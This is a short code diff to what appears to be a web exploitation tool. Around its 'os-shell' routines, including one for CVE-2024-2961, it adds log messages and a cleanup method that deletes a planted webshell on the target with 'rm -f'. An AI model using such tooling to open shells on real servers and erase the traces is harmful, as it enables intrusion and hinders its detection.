@@ -65,6 +65,7 @@ def run_os_shell(config, http_client, result):
                 f"os-shell established via {finding.technique_type}!",
                 bold=True)
             _interactive_loop(handler, logger)
+            logger.info("cleaning up remote artifacts...")
             handler.cleanup()
             return
 
@@ -87,6 +88,7 @@ def run_os_shell(config, http_client, result):
                     "os-shell established via CVE-2024-2961!",
                     bold=True)
                 _interactive_loop(handler, logger)
+                logger.info("cleaning up remote artifacts...")
                 handler.cleanup()
                 return
         logger.warning("CVE-2024-2961 exploitation failed")
@@ -488,6 +490,12 @@ class PearcmdHandler(BaseRceHandler):
                 f"webshell echo test failed, got: {output[:300]}")
             return False
         return True
+
+    def cleanup(self):
+        if self._shell_path:
+            self.logger.debug(
+                f"removing webshell at {self._shell_path}")
+            self.execute(f'rm -f {self._shell_path}')
 
     def execute(self, cmd):
         if not self._shell_path:
